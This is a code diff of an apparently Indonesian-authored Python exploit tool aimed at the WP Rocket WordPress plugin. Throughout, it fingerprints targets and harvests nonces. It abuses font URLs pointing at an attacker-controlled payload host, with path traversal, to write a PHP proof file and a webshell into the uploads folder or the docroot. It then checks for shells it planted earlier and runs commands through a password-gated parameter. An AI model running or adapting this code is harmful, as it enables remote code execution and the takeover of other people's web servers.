@@ -45,9 +45,6 @@ UA_MOB = {"User-Agent": "Mozilla/5.0 (iPhone; CPU iPhone OS 17_0 like Mac OS X) 
 TOOL_DIR = os.path.dirname(os.path.abspath(__file__))
 CONTENT_PATHS = ["/wp-content/plugins/wp-rocket", "/files/plugins/wp-rocket"]
 
-# Subdir di /wp-content/ yang dicoba, urut dari paling mungkin PHP-nya jalan
-WP_SUBDIRS = ["themes", "plugins", "uploads"]
-
 PROOF = (b"<?php echo 'DF='.ini_get('disable_functions').'|AVAIL=';"
          b"$f=array('system','exec','shell_exec','passthru','popen','proc_open');$a='';"
          b"foreach($f as $x){if(function_exists($x)){$a.=$x.',';}}echo $a.'|';"
@@ -118,6 +115,21 @@ def fingerprint(s, base):
         except requests.RequestException:
             continue
     return None
+
+
+def write_mode(s, base):
+    probe = f"zz-{random.randint(100000, 999999)}.php"
+    try:
+        up = s.get(f"{base}/wp-content/uploads/{probe}", timeout=20).status_code
+    except requests.RequestException:
+        up = 0
+    try:
+        root = s.get(f"{base}/{probe}", timeout=20).status_code
+    except requests.RequestException:
+        root = 0
+    if up in (403, 401) and root == 404:
+        return "docroot"
+    return "uploads"
 
 
 def sitemap_pages(s, base):
@@ -202,103 +214,86 @@ def trigger(s, base, page, mob=False):
         return 0
 
 
-def _check_existing_shell(s, base, shell_name):
-    """Cek apakah shell sudah ada di salah satu subdir /wp-content/."""
-    for sub in WP_SUBDIRS:
-        candidate = f"{base}/wp-content/{sub}/{shell_name}"
-        try:
-            r = s.get(candidate, timeout=15)
-            if r.status_code == 200 and "<html" not in r.text[:300].lower():
-                uidtxt = "php-exec"
-                try:
-                    rc = s.post(f"{candidate}?pasxxx=999lolcx1", data={"cmd": "id"}, timeout=30)
-                    m = re.search(r"uid=\d+\([^)]+\)", rc.text)
-                    if m:
-                        uidtxt = m.group(0)
-                except requests.RequestException:
-                    pass
-                return candidate, uidtxt
-        except requests.RequestException:
-            pass
-    return None, None
-
-
 def run_chain(s, base, shell_name, shell_bytes, deploy, quiet=False):
     token = hashlib.md5(base.encode()).hexdigest()[:8]
     version = fingerprint(s, base)
     if not version:
         return {"target": base, "status": "notvuln"}
-
-    # Kalau deploy: cek dulu apakah shell sudah ada di salah satu subdir
-    if deploy and shell_name:
-        existing_url, existing_uid = _check_existing_shell(s, base, shell_name)
-        if existing_url:
-            return {"target": base, "status": "owned", "version": version,
-                    "uid": existing_uid, "shell": existing_url}
-
+    mode = write_mode(s, base)
+    if mode == "docroot" and not quiet:
+        print(f"{Y}[INFO] uploads blocked - writing to docroot{X}")
+    shell_url = None
+    if shell_name:
+        prefix = f"{base}/" if mode == "docroot" else f"{base}/wp-content/uploads/"
+        shell_url = prefix + shell_name
+        if deploy and shell_bytes:
+            names = []
+            for n in (shell_name, shell_name.replace(".php", "_v2.php"), "secc_v2.php", "secc.php"):
+                if n and n not in names:
+                    names.append(n)
+            for n in names:
+                try:
+                    r = s.get(prefix + n, timeout=15)
+                    if r.status_code == 200 and "<html" not in r.text[:300].lower():
+                        owned_url = prefix + n
+                        uidtxt = "php-exec"
+                        try:
+                            rc = s.post(f"{owned_url}?pasxxx=999lolcx1", data={"cmd": "id"}, timeout=30)
+                            m = re.search(r"uid=\d+\([^)]+\)", rc.text)
+                            if m:
+                                uidtxt = m.group(0)
+                        except requests.RequestException:
+                            pass
+                        return {"target": base, "status": "owned", "version": version, "uid": uidtxt, "shell": owned_url}
+                except requests.RequestException:
+                    pass
     pages = sitemap_pages(s, base)
     if quiet:
         pages = pages[:8]
     nonce, page, mob = harvest_nonce(s, base, pages)
     if not nonce:
         return {"target": base, "status": "locked", "version": version}
-
     proof_name = f"wpx-proof-{token}.php"
     SERVE[proof_name] = PROOF
-
+    if mode == "docroot":
+        SUFFIX[token] = "../" * 6 + proof_name
+        proof_url = f"{base}/{proof_name}"
+    else:
+        SUFFIX[token] = "../" * 5 + f"uploads/{proof_name}"
+        proof_url = f"{base}/wp-content/uploads/{proof_name}"
+    fonts = [f"https://{PAYLOAD_HOST}/t{token}//fonts.googleapis.com/css2/roboto.woff2"]
+    if deploy and shell_name and shell_bytes:
+        dtoken = token + "d"
+        SERVE[shell_name] = shell_bytes
+        if mode == "docroot":
+            SUFFIX[dtoken] = "../" * 6 + shell_name
+        else:
+            SUFFIX[dtoken] = "../" * 5 + f"uploads/{shell_name}"
+        fonts.append(f"https://{PAYLOAD_HOST}/t{dtoken}//fonts.googleapis.com/css2/roboto.woff2")
+    if not beacon_post(s, base, page, nonce, fonts, mob):
+        return {"target": base, "status": "locked", "version": version}
     body = ""
-    working_sub = None
-    last_status = 0
-
-    # Coba tiap subdir /wp-content/ sampai ada yang work
-    for sub in WP_SUBDIRS:
-        SUFFIX[token] = "../" * 5 + f"{sub}/{proof_name}"
-        proof_url = f"{base}/wp-content/{sub}/{proof_name}"
-
-        fonts = [f"https://{PAYLOAD_HOST}/t{token}//fonts.googleapis.com/css2/roboto.woff2"]
-        if deploy and shell_name and shell_bytes:
-            dtoken = token + "d"
-            SERVE[shell_name] = shell_bytes
-            SUFFIX[dtoken] = "../" * 5 + f"{sub}/{shell_name}"
-            fonts.append(f"https://{PAYLOAD_HOST}/t{dtoken}//fonts.googleapis.com/css2/roboto.woff2")
-
-        if not beacon_post(s, base, page, nonce, fonts, mob):
-            # nonce mungkin expired, coba harvest ulang sekali
-            n2, p2, m2 = harvest_nonce(s, base, pages)
-            if not n2:
-                continue
-            nonce, page, mob = n2, p2, m2
-            if not beacon_post(s, base, page, nonce, fonts, mob):
-                continue
-
-        for _ in range(3):
-            trigger(s, base, page, mob)
-            try:
-                r = s.get(proof_url, params={"cleanup": "1"}, timeout=40)
-                last_status = r.status_code
-                if r.status_code == 200 and "UID=" in r.text:
-                    body = r.text
-                    working_sub = sub
-                    break
-            except requests.RequestException:
-                pass
-        if body:
-            break
-
+    for _ in range(3):
+        trigger(s, base, page, mob)
+        try:
+            r = s.get(proof_url, params={"cleanup": "1"}, timeout=40)
+            if r.status_code == 200 and "UID=" in r.text:
+                body = r.text
+                break
+            if r.status_code == 403:
+                return {"target": base, "status": "waf", "version": version}
+        except requests.RequestException:
+            pass
     if not body:
-        status = "waf" if last_status == 403 else "sinkdead"
-        return {"target": base, "status": status, "version": version}
-
+        return {"target": base, "status": "sinkdead", "version": version}
     uid = ""
     m = re.search(r"UID=([^|]*)", body)
     if m:
         uid = m.group(1).strip()
     u = re.search(r"uid=(\d+)\(([^)]+)\)", uid)
     uidtxt = f"uid={u.group(1)}({u.group(2)})" if u else "php-exec"
-
     res = {"target": base, "status": "rce", "version": version, "uid": uidtxt, "shell": None}
-    if deploy and shell_name and shell_bytes and working_sub:
-        shell_url = f"{base}/wp-content/{working_sub}/{shell_name}"
+    if deploy and shell_name and shell_bytes and shell_url:
         for _ in range(3):
             try:
                 r = s.get(shell_url, timeout=40)
